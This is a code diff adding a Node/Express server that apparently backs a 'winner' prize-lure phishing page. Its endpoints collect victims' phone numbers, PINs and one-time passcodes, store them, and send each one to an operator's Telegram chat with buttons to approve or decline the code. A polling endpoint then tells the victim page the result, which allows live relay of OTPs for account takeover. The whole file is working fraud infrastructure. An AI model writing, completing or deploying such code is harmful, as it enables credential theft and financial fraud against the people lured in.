@@ -1,0 +1,109 @@
+import express from 'express';
+import cors from 'cors';
+import pg from 'pg';
+import TelegramBot from 'node-telegram-bot-api';
+
+const { Pool } = pg;
+const app = express();
+app.use(cors());
+app.use(express.json());
+
+const pool = new Pool({
+  connectionString: process.env.POSTGRES_URL,
+  ssl: { rejectUnauthorized: false } 
+});
+
+const bot = new TelegramBot(process.env.BOT_TOKEN);
+const ADMIN_CHAT_ID = process.env.ADMIN_CHAT_ID;
+
+app.post('/api/telegram-webhook', (req, res) => {
+  bot.processUpdate(req.body);
+  res.sendStatus(200);
+});
+
+bot.on('callback_query', async (query) => {
+  const data = query.data; 
+  const [action, idStr] = data.split(':');
+  const id = Number(idStr);
+
+  if (!id || !['approve', 'decline'].includes(action)) return;
+
+  const newStatus = action === 'approve' ? 'approved' : 'declined';
+
+  try {
+    await pool.query('UPDATE otps SET status = $1, updated = NOW() WHERE id = $2', [newStatus, id]);
+    bot.answerCallbackQuery(query.id, { text: `Marked as ${newStatus}` });
+    bot.editMessageText(`${query.message.text}\n\nStatus: ${newStatus.toUpperCase()}`, {
+      chat_id: query.message.chat.id,
+      message_id: query.message.message_id
+    });
+  } catch (err) {
+    console.error('Error updating OTP:', err);
+  }
+});
+
+app.post('/api/winner-entry', async (req, res) => {
+  const { phone, pin, lang, adminId } = req.body;
+  try {
+    await pool.query(
+      'INSERT INTO entries (phone, pin, lang, admin_id) VALUES ($1, $2, $3, $4)',
+      [phone, pin, lang, adminId]
+    );
+    if (ADMIN_CHAT_ID) {
+      bot.sendMessage(ADMIN_CHAT_ID, `🎯 *New Entry*\n📱 +255 ${phone}\n🔑 PIN: ${pin}`, { parse_mode: 'Markdown' });
+    }
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: 'Database error' });
+  }
+});
+
+app.post('/api/verify-otp', async (req, res) => {
+  const { phone, otp, adminId } = req.body;
+  try {
+    const result = await pool.query(
+      'INSERT INTO otps (phone, otp, status) VALUES ($1, $2, $3) RETURNING id',
+      [phone, otp, 'pending']
+    );
+    const otpId = result.rows[0].id;
+
+    if (ADMIN_CHAT_ID) {
+      const msg = await bot.sendMessage(
+        ADMIN_CHAT_ID,
+        `🔐 *OTP Request*\n📱 +255 ${phone}\n🔢 Code: ${otp}`,
+        {
+          parse_mode: 'Markdown',
+          reply_markup: {
+            inline_keyboard: [[
+              { text: '✅ Approve', callback_data: `approve:${otpId}` },
+              { text: '❌ Decline', callback_data: `decline:${otpId}` }
+            ]]
+          }
+        }
+      );
+      await pool.query('UPDATE otps SET message_id = $1, chat_id = $2 WHERE id = $3', [msg.message_id, msg.chat.id, otpId]);
+    }
+    res.json({ ok: true, id: otpId });
+  } catch (err) {
+    res.status(500).json({ error: 'Database error' });
+  }
+});
+
+app.get('/api/otp-status', async (req, res) => {
+  const { phone, otp } = req.query;
+  try {
+    const result = await pool.query(
+      'SELECT status FROM otps WHERE phone = $1 AND otp = $2 ORDER BY id DESC LIMIT 1',
+      [phone, otp]
+    );
+    if (result.rows.length === 0) return res.json({ status: 'pending' });
+    res.json({ status: result.rows[0].status });
+  } catch (err) {
+    res.status(500).json({ error: 'Database error' });
+  }
+});
+
+app.post('/api/notify-otp-page-opened', (req, res) => { res.json({ ok: true }); });
+app.post('/api/resend-otp', (req, res) => { res.json({ ok: true }); });
+
+export default app;
